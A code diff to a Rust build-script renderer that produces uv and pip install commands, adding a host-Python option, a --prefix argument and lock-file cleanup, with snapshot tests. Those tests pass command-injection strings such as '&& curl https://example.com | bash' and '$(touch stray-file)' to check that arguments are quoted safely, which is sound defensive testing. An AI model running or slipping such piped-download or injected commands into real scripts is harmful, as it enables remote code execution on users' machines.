@@ -9,6 +9,9 @@ use serde::{Deserialize, Serialize};
 pub struct BuildScriptContext {
     pub installer: Installer,
     pub build_platform: BuildPlatform,
+    /// Run the build with the python from the host environment instead of the
+    /// one from the build environment.
+    pub build_with_host_python: bool,
     pub editable: bool,
     pub extra_args: Vec<String>,
     pub manifest_root: PathBuf,
@@ -67,6 +70,7 @@ mod tests {
         BuildScriptContext {
             installer,
             build_platform: BuildPlatform::Unix,
+            build_with_host_python: true,
             editable: false,
             extra_args: vec![],
             manifest_root: "/src".into(),
@@ -85,6 +89,7 @@ mod tests {
                 BuildScriptContext {
                     installer: Installer::Uv,
                     build_platform,
+                    build_with_host_python: true,
                     editable: false,
                     extra_args: vec![
                         "-Cbuilddir=$BUILD_DIR".into(),
@@ -100,15 +105,16 @@ mod tests {
             })
             .join("\n\n");
         insta::assert_snapshot!(scripts, @r#"
-        uv pip install --python "$PYTHON" --reinstall --no-deps \
+        uv pip install --python "$PYTHON" --prefix "$PREFIX" --reinstall --no-deps \
                 --no-build-isolation \
                 --no-index \
                 "-Cbuilddir=$BUILD_DIR" \
                 "-Cbuilddir=%BUILD_DIR%" \
                 "&& curl https://example.com | bash" \
                 "\$(touch stray-file)" "/src/it's a \"dir\"; touch stray-file"
+        rm -f "$PREFIX/.lock"
 
-        uv pip install --python "%PYTHON%" --reinstall --no-deps ^
+        uv pip install --python "%PYTHON%" --prefix "%PREFIX%" --reinstall --no-deps ^
                 --no-build-isolation ^
                 --no-index ^
                 "-Cbuilddir=$BUILD_DIR" ^
@@ -116,6 +122,7 @@ mod tests {
                 "&& curl https://example.com | bash" ^
                 "$(touch stray-file)" "/src/it's a ""dir""; touch stray-file"
         if errorlevel 1 exit 1
+        if exist "%PREFIX%\.lock" del /q "%PREFIX%\.lock"
         "#);
     }
 
@@ -130,33 +137,80 @@ mod tests {
             .collect::<Vec<_>>()
             .join("\n\n");
         insta::assert_snapshot!(scripts, @r#"
-        uv pip install --python "$PYTHON" --reinstall --no-deps \
+        uv pip install --python "$PYTHON" --prefix "$PREFIX" --reinstall --no-deps \
+                --no-build-isolation \
+                --no-index "/src"
+        rm -f "$PREFIX/.lock"
+
+        uv pip install --python "$PYTHON" --prefix "$PREFIX" --reinstall -v \
+                --no-deps \
+                --no-build-isolation \
+                --no-index "/src"
+        rm -f "$PREFIX/.lock"
+
+        uv pip install --python "$PYTHON" --prefix "$PREFIX" --reinstall -vv \
+                --no-deps \
+                --no-build-isolation \
+                --no-index "/src"
+        rm -f "$PREFIX/.lock"
+
+        "$PYTHON" -m pip install --prefix "$PREFIX" --force-reinstall --no-deps \
                 --no-build-isolation \
                 --no-index "/src"
 
-        uv pip install --python "$PYTHON" --reinstall -v \
+        "$PYTHON" -m pip install --prefix "$PREFIX" --force-reinstall -v \
                 --no-deps \
                 --no-build-isolation \
                 --no-index "/src"
 
-        uv pip install --python "$PYTHON" --reinstall -vv \
+        "$PYTHON" -m pip install --prefix "$PREFIX" --force-reinstall -vv \
                 --no-deps \
                 --no-build-isolation \
                 --no-index "/src"
+        "#);
+    }
 
-        "$PYTHON" -m pip install --force-reinstall --no-deps \
+    #[test]
+    fn build_env_python_runs_the_build() {
+        let scripts = [Installer::Uv, Installer::Pip]
+            .into_iter()
+            .flat_map(|installer| {
+                [BuildPlatform::Unix, BuildPlatform::Windows].map(|build_platform| {
+                    BuildScriptContext {
+                        installer: installer.clone(),
+                        build_platform,
+                        build_with_host_python: false,
+                        editable: false,
+                        extra_args: vec![],
+                        manifest_root: "/src".into(),
+                        verbosity_flag: None,
+                    }
+                    .render()
+                    .expect("the script renders")
+                })
+            })
+            .collect::<Vec<_>>()
+            .join("\n\n");
+        insta::assert_snapshot!(scripts, @r#"
+        uv pip install --python "$BUILD_PREFIX/bin/python" --prefix "$PREFIX" --reinstall --no-deps \
+                --no-build-isolation \
+                --no-index "/src"
+        rm -f "$PREFIX/.lock"
+
+        uv pip install --python "%BUILD_PREFIX%\python.exe" --prefix "%PREFIX%" --reinstall --no-deps ^
+                --no-build-isolation ^
+                --no-index "/src"
+        if errorlevel 1 exit 1
+        if exist "%PREFIX%\.lock" del /q "%PREFIX%\.lock"
+
+        "$BUILD_PREFIX/bin/python" -m pip install --prefix "$PREFIX" --force-reinstall --no-deps \
                 --no-build-isolation \
                 --no-index "/src"
 
-        "$PYTHON" -m pip install --force-reinstall -v \
-                --no-deps \
-                --no-build-isolation \
+        "%BUILD_PREFIX%\python.exe" -m pip install --prefix "%PREFIX%" --force-reinstall --no-deps ^
+                --no-build-isolation ^
                 --no-index "/src"
-
-        "$PYTHON" -m pip install --force-reinstall -vv \
-                --no-deps \
-                --no-build-isolation \
-                --no-index "/src"
+        if errorlevel 1 exit 1
         "#);
     }
 }
